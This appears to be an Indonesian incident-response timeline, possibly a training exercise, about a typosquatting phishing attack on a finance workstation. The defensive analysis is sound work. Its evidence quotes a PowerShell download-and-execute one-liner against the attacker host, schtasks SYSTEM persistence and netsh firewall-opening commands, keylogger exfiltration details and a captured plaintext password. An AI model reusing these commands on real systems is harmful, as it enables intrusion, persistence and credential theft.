@@ -1,0 +1,286 @@
+Host            : WKS-FIN-042 (192.168.10.57)
+user            : aris.pramudya (Divisi Finance - PT Samudra Finance)
+Tanggal Insiden : 11 Maret 2025 
+
+
+1. 09:00:35 - 09:00:41 WIB
+  Email phishing dengan judul "Klaim Benefit Kesehatan 2025 - Konfirmasi Diperlukan
+  (Ref HR-2025-03)"
+Artefak Pendukung:
+  - inbox_export\HR_Benefit_Claim.eml
+
+
+2. 09:13:05 - 09:13:22 WIB
+  user menekan link phishing http://rnicrosoft.com/benefit/claim?ref=HR-2025-03
+  di Microsoft Edge.
+Artefak Pendukung:
+  - WKS-FIN-042_20250311_security_sysmon.csv:
+      2025-03-11 09:13:05.012,Sysmon,22,dns_query,Query: rnicrosoft.com,,,38.134.189.93,
+      2025-03-11 09:13:22.905,Sysmon,1,process_create,,"""C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe"" http://rnicrosoft.com/benefit/claim?ref=HR-2025-03",explorer.exe,,
+  - browser_history.csv:
+      2025-03-11 09:13:14,http://rnicrosoft.com/benefit/claim?ref=HR-2025-03,Portal Benefit Kesehatan - HRD
+  - traffic.pcap:
+      41	2025-03-11 09:13:05.000000	383.157700	192.168.10.57	192.168.10.1	DNS	74	Standard query 0x1a31 A rnicrosoft.com
+      46	2025-03-11 09:13:14.200000	0.199200	192.168.10.57	38.134.189.93	HTTP	280	GET /benefit/claim?ref=HR-2025-03 HTTP/1.1 
+
+3. 09:14:02 WIB 
+  user menginput kredensial di halaman phishing. Data terkirim dalam
+  bentuk plaintext melalui HTTP POST tanpa enkripsi. Halaman balasan
+  menampilkan instruksi social engineering agar user membuka
+  PowerShell sebagai Administrator dan mem-paste perintah PowerShell.
+Artefak Pendukung:
+  - browser_history.csv:
+      2025-03-11 09:14:02,http://rnicrosoft.com/benefit/claim/submit,Verifikasi Perangkat
+  - traffic.pcap:
+      56	2025-03-11 09:14:02.180000	0.179200	192.168.10.57	38.134.189.93	HTTP	244	POST /benefit/claim/submit HTTP/1.1  (application/x-www-form-urlencoded)
+        plaintext: "emp_id=aris.pramudya&password=Samudra#2025&otp=&submit=Login"
+      58	2025-03-11 09:14:02.610000	0.429700	38.134.189.93	192.168.10.57	HTTP	552	HTTP/1.1 200 OK  (text/html)
+
+4. 09:15:16 WIB
+  Microsoft Edge mengunduh file berbahaya DeviceTrust-Setup.exe (berukuran
+  1.315 bytes) ke folder Downloads.
+Artefak Pendukung:
+  - WKS-FIN-042_20250311_security_sysmon.csv:
+      2025-03-11 09:15:16.207,Sysmon,11,file_create,,msedge.exe,,,C:\users\aris.pramudya\Downloads\DeviceTrust-Setup.exe
+  - browser_history.csv:
+      2025-03-11 09:15:16,http://rnicrosoft.com/portal/DeviceTrust-Setup.exe,DeviceTrust-Setup.exe
+  - downloads_listing.csv:
+      DeviceTrust-Setup.exe,1315,2025-03-11 09:15:16
+  - traffic.pcap:
+      66	2025-03-11 09:15:16.220000	0.219200	192.168.10.57	38.134.189.93	HTTP	274	GET /portal/DeviceTrust-Setup.exe HTTP/1.1
+      68	2025-03-11 09:15:16.740000	0.519700	38.134.189.93	192.168.10.57	HTTP	1535	HTTP/1.1 200 OK
+
+5. 09:21:02 - 09:21:41 WIB
+  user membuka PowerShell sebagai Administrator, lalu menjalankan perintah
+  dari halaman phishing untuk mengambil dan langsung menjalankan skrip
+  verify-device.ps1 dari server penyerang.
+Artefak Pendukung:
+  - WKS-FIN-042_20250311_security_sysmon.csv:
+      2025-03-11 09:21:02.663,Sysmon,1,process_create,"Run as Administrator - IntegrityLevel High, member of Administrators",C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,explorer.exe,,
+      2025-03-11 09:21:39.115,Sysmon,1,process_create,,"powershell -NoProfile -Command ""Invoke-Expression (New-Object Net.WebClient).DownloadString('http://rnicrosoft.com/portal/verify-device.ps1')""",C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,,
+  - ConsoleHost_history.txt:
+      powershell -NoProfile -Command "Invoke-Expression (New-Object Net.WebClient).DownloadString('http://rnicrosoft.com/portal/verify-device.ps1')"
+  - prefetch_listing.csv:
+      POWERSHELL.EXE-9B1FD5A7.prefetch,6,2025-03-11 09:21:39,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+  - traffic.pcap:
+      76	2025-03-11 09:21:41.150000	0.149200	192.168.10.57	38.134.189.93	HTTP	213	GET /portal/verify-device.ps1 HTTP/1.1
+      78	2025-03-11 09:21:41.420000	0.269700	38.134.189.93	192.168.10.57	HTTP	608	HTTP/1.1 200 OK  (text/plain)
+
+6. 09:21:41 - 09:22:08 WIB
+  Skrip verify-device.ps1 secara otomatis melakukan 4 hal:
+  1. Menyalin DeviceTrust-Setup.exe ke C:\users\aris.pramudya\AppData\Roaming\svchost.exe
+     agar menyamar seperti file bawaan Windows (09:21:41).
+  2. Menjalankan svchost.exe palsu tersebut (09:22:03).
+  3. Membuat jadwal otomatis (\Microsoft\Windows\UpdateHelper) agar program
+     berbahaya selalu jalan tiap komputer dinyalakan dengan hak akses SYSTEM (09:22:05).
+  4. Menambahkan aturan Windows Firewall "DeviceTrust Sync" untuk membuka port
+     6769 agar penyerang bisa terhubung masuk ke komputer user (09:22:08).
+Artefak Pendukung:
+  - WKS-FIN-042_20250311_security_sysmon.csv:
+      2025-03-11 09:21:41.882,Sysmon,11,file_create,,powershell.exe,,,C:\users\aris.pramudya\AppData\Roaming\svchost.exe
+      2025-03-11 09:22:03.004,Sysmon,1,process_create,,C:\users\aris.pramudya\AppData\Roaming\svchost.exe,powershell.exe,,
+      2025-03-11 09:22:05.310,Sysmon,1,process_create,,"schtasks /create /tn ""\Microsoft\Windows\UpdateHelper"" /tr ""C:\users\aris.pramudya\AppData\Roaming\svchost.exe"" /sc onstart /ru SYSTEM /f",powershell.exe,,
+      2025-03-11 09:22:08.441,Sysmon,1,process_create,,"C:\Windows\System32\netsh.exe advfirewall firewall add rule name=""DeviceTrust Sync"" dir=in action=allow program=""C:\users\aris.pramudya\AppData\Roaming\svchost.exe"" localport=6769 protocol=TCP enable=yes",powershell.exe,,
+  - autoruns_export.csv:
+      Task,\Microsoft\Windows\UpdateHelper,C:\users\aris.pramudya\AppData\Roaming\svchost.exe,OnStart (SYSTEM),(unsigned),Not verified
+  - prefetch_listing.csv:
+      SVCHOST.EXE-7C1D08EA.prefetch,1,2025-03-11 09:22:03,C:\users\aris.pramudya\AppData\Roaming\svchost.exe
+
+7. 09:22:06 WIB
+  Komputer user mengirim laporan nama perangkat (WKS-FIN-042) ke server
+  penyerang, lalu server menampilkan halaman palsu "Terima kasih, Klaim Anda
+  sedang diproses" agar user tidak curiga.
+Artefak Pendukung:
+  - traffic.pcap:
+      86	2025-03-11 09:22:06.220000	0.219200	192.168.10.57	38.134.189.93	HTTP	270	GET /portal/session.php?cn=WKS-FIN-042&v=1 HTTP/1.1
+      88	2025-03-11 09:22:06.380000	0.159700	38.134.189.93	192.168.10.57	HTTP	284	HTTP/1.1 200 OK  (text/html)
+
+8. 09:23:18 - 09:24:54 WIB
+  Koneksi penyerang ke 1: Penyerang (38.134.189.93) masuk ke komputer user
+  lewat port 6769. Program svchost.exe palsu langsung mengirim 6 rekaman
+  ketikan keyboard user (seq 1-6) dari Outlook, Edge (Rekon Finance), dan
+  Excel (finance-rekon.xlsx).
+Artefak Pendukung:
+  - WKS-FIN-042_20250311_security_sysmon.csv:
+      2025-03-11 09:23:18.300,Sysmon,3,network_connect,Inbound - local port 6769,C:\users\aris.pramudya\AppData\Roaming\svchost.exe,,38.134.189.93,remote_port=ephemeral
+  - traffic.pcap:
+      93	2025-03-11 09:23:18.000000	71.217700	38.134.189.93	192.168.10.57	TCP	54	51022 -> 6769 [SYN] Seq=0 Win=64240 Len=0
+      96	2025-03-11 09:23:18.300000	0.299200	192.168.10.57	38.134.189.93	TCP	95	6769 -> 51022 [PSH, ACK] Seq=1 Ack=1 Win=64240 Len=41
+      100	2025-03-11 09:23:30.000000	11.599700	192.168.10.57	38.134.189.93	TCP	215	6769 -> 51022 [PSH, ACK] Seq=42 Ack=14 Win=64240 Len=161
+        isi: rekaman ketikan user (Base64) (Paket #100-116)
+
+9. 09:23:52 WIB
+  Sistem keamanan EDR mendeteksi pembuatan jadwal otomatis
+  \Microsoft\Windows\UpdateHelper yang mencurigakan (level Medium), tetapi
+  tidak memblokirnya karena kebijakan EDR hanya mencatat laporan saja (report-only).
+Artefak Pendukung:
+  - edr_alerts.csv:
+      2025-03-11 09:23:52,Medium,Policy: pembuatan scheduled task di luar baseline IT,schtasks.exe,"Task ""\Microsoft\Windows\UpdateHelper"" - image tidak bertanda tangan",Reported - no action (kebijakan report-only)
+
+10. 10:12:03 WIB & 10:58:51 WIB
+  Koneksi penyerang ke 2 dan ke 3: Penyerang (38.134.189.93) kembali terhubung lewat
+  port 6769 dan mengambil rekaman ketikan user di Excel (finance-rekon.xlsx),
+  yaitu seq=7 (10:12:03) dan seq=8 (10:58:51).
+Artefak Pendukung:
+  - WKS-FIN-042_20250311_security_sysmon.csv:
+      2025-03-11 10:12:03.400,Sysmon,3,network_connect,Inbound - local port 6769,C:\users\aris.pramudya\AppData\Roaming\svchost.exe,,38.134.189.93,remote_port=ephemeral
+      2025-03-11 10:58:51.200,Sysmon,3,network_connect,Inbound - local port 6769,C:\users\aris.pramudya\AppData\Roaming\svchost.exe,,38.134.189.93,remote_port=ephemeral
+  - traffic.pcap:
+      131	2025-03-11 10:12:03.000000	2302.397700	38.134.189.93	192.168.10.57	TCP	54	51040 -> 6769 [SYN] Seq=0 Win=64240 Len=0
+      134	2025-03-11 10:12:03.200000	0.199200	192.168.10.57	38.134.189.93	TCP	207	6769 -> 51040 [PSH, ACK] Seq=1 Ack=1 Win=64240 Len=153
+      141	2025-03-11 10:58:51.000000	2807.097700	38.134.189.93	192.168.10.57	TCP	54	51066 -> 6769 [SYN] Seq=0 Win=64240 Len=0
+      144	2025-03-11 10:58:51.200000	0.199200	192.168.10.57	38.134.189.93	TCP	223	6769 -> 51066 [PSH, ACK] Seq=1 Ack=1 Win=64240 Len=169        
+
+11. 11:03:19 WIB
+  Pemindaian cepat (Quick Scan) antivirus/EDR selesai dengan hasil "tidak ada
+  temuan", artinya program berbahaya tersebut lolos dari scan biasa.
+Artefak Pendukung:
+  - edr_alerts.csv:
+      2025-03-11 11:03:19,Info,Quick scan,MsMpEng.exe,"Selesai, tidak ada temuan",Completed
+
+12. 14:05:26 WIB
+  Koneksi penyerang ke 4: Penyerang (38.134.189.93) kembali mengambil rekaman
+  ketikan user di Outlook ("re: rekon maret"), yaitu seq=9, lewat port 6769.
+Artefak Pendukung:
+  - WKS-FIN-042_20250311_security_sysmon.csv:
+      2025-03-11 14:05:26.100,Sysmon,3,network_connect,Inbound - local port 6769,C:\users\aris.pramudya\AppData\Roaming\svchost.exe,,38.134.189.93,remote_port=ephemeral
+  - traffic.pcap:
+      173	2025-03-11 14:05:26.000000	3789.197700	38.134.189.93	192.168.10.57	TCP	54	51071 -> 6769 [SYN] Seq=0 Win=64240 Len=0
+      176	2025-03-11 14:05:26.200000	0.199200	192.168.10.57	38.134.189.93	TCP	219	6769 -> 51071 [PSH, ACK] Seq=1 Ack=1 Win=64240 Len=165
+        isi: rekaman ketikan user (Base64) seq=9
+
+13. 14:40:11 - 14:41:02 WIB
+  user membuka situs BNI Internet Banking (https://ibank.bni.co.id/) saat
+  program perekam ketikan (keylogger) masih aktif berjalan, sehingga data login
+  atau PIN bank berisiko ikut terekam.
+Artefak Pendukung:
+  - WKS-FIN-042_20250311_security_sysmon.csv:
+      2025-03-11 14:40:11.012,Sysmon,22,dns_query,Query: ibank.bni.co.id,,,202.6.211.180,
+  - browser_history.csv:
+      2025-03-11 14:41:02,https://ibank.bni.co.id/,BNI Internet Banking
+
+14. 15:44:09 WIB
+  Koneksi penyerang #5: Penyerang (38.134.189.93) kembali mengambil rekaman
+  ketikan user di Edge ("Rekon Finance"), yaitu seq=10, lewat port 6769. Ini
+  membuktikan perekam ketikan masih aktif setelah user membuka Internet Banking.
+Artefak Pendukung:
+  - WKS-FIN-042_20250311_security_sysmon.csv:
+      2025-03-11 15:44:09.150,Sysmon,3,network_connect,Inbound - local port 6769,C:\users\aris.pramudya\AppData\Roaming\svchost.exe,,38.134.189.93,remote_port=ephemeral
+  - traffic.pcap:
+      197	2025-03-11 15:44:09.000000	3835.347700	38.134.189.93	192.168.10.57	TCP	54	51084 -> 6769 [SYN] Seq=0 Win=64240 Len=0
+      200	2025-03-11 15:44:09.200000	0.199200	192.168.10.57	38.134.189.93	TCP	196	6769 -> 51084 [PSH, ACK] Seq=1 Ack=1 Win=64240 Len=142
+
+15. 17:12:49 WIB
+  user selesai bekerja dan logoff dari komputer. Namun jadwal otomatis
+  \Microsoft\Windows\UpdateHelper dan aturan firewall port 6769 masih ada,
+  sehingga program berbahaya akan aktif lagi saat komputer dinyalakan kembali.
+Artefak Pendukung:
+  - WKS-FIN-042_20250311_security_sysmon.csv:
+      2025-03-11 17:12:49.120,Security,4634,logoff,Logon Type 2 (Interactive),,,,
+
+
+HASIL DECODE 10 PAYLOAD KEYLOGGER BASE64 (dari traffic.pcap Port 6769)
+
+- seq=1  (09:23:30): winlog|aris.pramudya|12.0|Inbox - aris.pramudya@samudra.co.id - Outlook|keystrokes=re: rekon maret[enter]
+- seq=2  (09:23:44): winlog|aris.pramudya|26.0|Rekon Finance - Microsoft Edge|keystrokes=cari selisih[enter]
+- seq=3  (09:23:59): winlog|aris.pramudya|41.0|Microsoft Excel - finance-rekon.xlsx|keystrokes=B7:=SUM(B3:B6)[enter]
+- seq=4  (09:24:16): winlog|aris.pramudya|58.0|Microsoft Excel - finance-rekon.xlsx|keystrokes=A3:realisasi[tab]B3:1250000[enter]
+- seq=5  (09:24:32): winlog|aris.pramudya|74.0|Inbox - aris.pramudya@samudra.co.id - Outlook|keystrokes=re: rekon maret[enter]
+- seq=6  (09:24:54): winlog|aris.pramudya|96.0|Rekon Finance - Microsoft Edge|keystrokes=cari selisih[enter]
+- seq=7  (10:12:03): winlog|aris.pramudya|36723.0|Microsoft Excel - finance-rekon.xlsx|keystrokes=B7:=SUM(B3:B6)[enter]
+- seq=8  (10:58:51): winlog|aris.pramudya|39531.0|Microsoft Excel - finance-rekon.xlsx|keystrokes=A3:realisasi[tab]B3:1250000[enter]
+- seq=9  (14:05:26): winlog|aris.pramudya|50726.0|Inbox - aris.pramudya@samudra.co.id - Outlook|keystrokes=re: rekon maret[enter]
+- seq=10 (15:44:09): winlog|aris.pramudya|56649.0|Rekon Finance - Microsoft Edge|keystrokes=cari selisih[enter]
+
+
+
+
+
+================================================================================
+4. REKOMENDASI TINDAKAN SELANJUTNYA
+================================================================================
+
+A. SEGERA / CONTAINMENT (0 - 1 JAM)
+   1. Isolasi jaringan WKS-FIN-042 (192.168.10.57) dari LAN/internet melalui EDR
+      atau cabut kabel jaringan (jangan langsung matikan paksa jika ingin
+      mengambil memory dump forensik).
+   2. Reset password dan cabut semua sesi aktif akun aris.pramudya di Active
+      Directory, SSO, dan Microsoft 365 (Revoke Refresh Tokens).
+   3. Blokir seluruh IOC di perimeter (Firewall, Proxy, DNS): IP 38.134.189.93,
+      domain rnicrosoft.com, serta trafik TCP port 6769.
+   4. Amankan akses perbankan: instruksikan aris.pramudya segera mengganti
+      password/PIN/token BNI Internet Banking dari perangkat bersih dan
+      memeriksa mutasi rekening terkait.
+
+B. INVESTIGASI LANJUTAN / THREAT HUNTING (1 - 24 JAM)
+   1. Audit log sign-in Office 365, VPN, Domain Controller, dan File Server FS01
+      sejak 11 Maret 2025 09:14 WIB untuk memastikan kredensial aris.pramudya
+      belum disalahgunakan dari IP asing.
+   2. Email Sweep di Mail Gateway (mx.samudra.co.id): cari seluruh penerima
+      email dari rnicrosoft.com / IP 38.134.189.93, hapus (purge) dari semua
+      inbox, dan cek apakah ada karyawan lain yang mengklik tautan tersebut.
+   3. Endpoint Hunting di seluruh workstation: cari hash
+      7fee9bd9bb1ec0ac3755faa08952fcd8fdce9b1653bbc5509f9de41dae57c254, task
+      \Microsoft\Windows\UpdateHelper, firewall rule "DeviceTrust Sync", dan
+      svchost.exe di luar C:\Windows\System32.
+   4. Klarifikasi ConsoleHost_history.txt baris 14-17 (Get-Service, schtasks
+      /query, whoami /priv, Get-Process APPDATA) ke tim IT/SOC untuk memastikan
+      perintah tersebut memang berasal dari proses triage, bukan discovery
+      penyerang.
+
+C. ERADICATION & RECOVERY
+   1. Setelah bukti forensik diamankan, lakukan re-image (install ulang bersih)
+      OS pada WKS-FIN-042 karena kompromi telah mencapai level SYSTEM.
+
+D. HARDENING JANGKA PANJANG (PREVENTIVE)
+   1. Terapkan Principle of Least Privilege: cabut hak Local Administrator dari
+      akun karyawan non-IT (termasuk Divisi Finance).
+   2. Ubah mode EDR dari report-only ke Prevent/Block dan tambahkan deteksi
+      perilaku untuk PowerShell IEX/DownloadString, svchost.exe di luar
+      System32, dan netsh advfirewall.
+   3. Perketat Email Security: karantina/tolak email dengan dmarc=fail dan
+      spf=softfail di mail gateway, serta tambahkan banner [EXTERNAL].
+   4. Wajibkan MFA (Multi-Factor Authentication) pada SSO, Office 365, dan VPN.
+   5. Batasi PowerShell (Constrained Language Mode / AppLocker / WDAC) bagi
+      user standar serta aktifkan PowerShell Script Block Logging (Event 4104).
+
+
+================================================================================
+5. KONSEP POSTER SECURITY AWARENESS (KARYAWAN NON-IT & IT)
+================================================================================
+
+JUDUL   : WASPADA JEBAKAN "KLIK & PASTE"!
+SUBJUDUL: Satu Perintah Palsu Bisa Membuka Pintu Perusahaan ke Peretas
+          (Program Security Awareness - PT Samudra Finance)
+
+3 TANDA BAHAYA YANG WAJIB DIKENALI (UNTUK SEMUA KARYAWAN):
+1. Cek Alamat Pengirim & Link dengan Teliti!
+   - Waspadai domain "kembar palsu" (typosquatting): rnicrosoft.com ('r'+'n')
+     BUKAN microsoft.com ('m').
+   - Portal resmi HRD/Finance selalu memakai domain internal (*.samudra.co.id /
+     *.samudra.local) dan HTTPS (ikon gembok), bukan HTTP biasa.
+2. Jangan Terpancing Rasa Panik atau Iming-Iming Uang!
+   - "Saldo benefit Rp 2,45 juta segera hangus!" adalah taktik penipuan agar
+     user bertindak terburu-buru.
+   - Selalu verifikasi info benefit/klaim langsung ke tim HRD atau buka portal
+     resmi dari bookmark.
+3. DILARANG Copy-Paste Perintah ke PowerShell / CMD!
+   - ATURAN EMAS: Tidak ada proses resmi HRD, Bank, atau Verifikasi Perangkat
+     yang meminta karyawan membuka PowerShell / Run as Administrator lalu
+     menempel (paste) kode dari website.
+
+CHECKLIST KHUSUS TIM IT & ADMIN:
+- Least Privilege  : Jangan berikan hak Local Administrator pada akun kerja
+                     harian karyawan.
+- Mail & MFA       : Tolak/karantina email DMARC=fail dan wajibkan MFA di semua
+                     akses SSO.
+- EDR Active Mode  : Pastikan EDR berjalan di mode Block/Prevent, bukan
+                     Report-Only.
+- Monitor Anomali  : Waspadai svchost.exe di luar System32, pembuatan schtasks
+                     oleh user, dan pembukaan port firewall via netsh.
+
+MERASA TERLANJUR KLIK ATAU MEMASUKKAN PASSWORD?
+JANGAN PANIK & JANGAN DIAMKAN!
+1. Putuskan koneksi internet / Wi-Fi komputer segera.
+2. Jangan matikan paksa PC (agar tim SOC bisa melakukan investigasi).
+3. Segera lapor ke SOC / IT Security: soc@samudra.co.id | Ext. 1337.
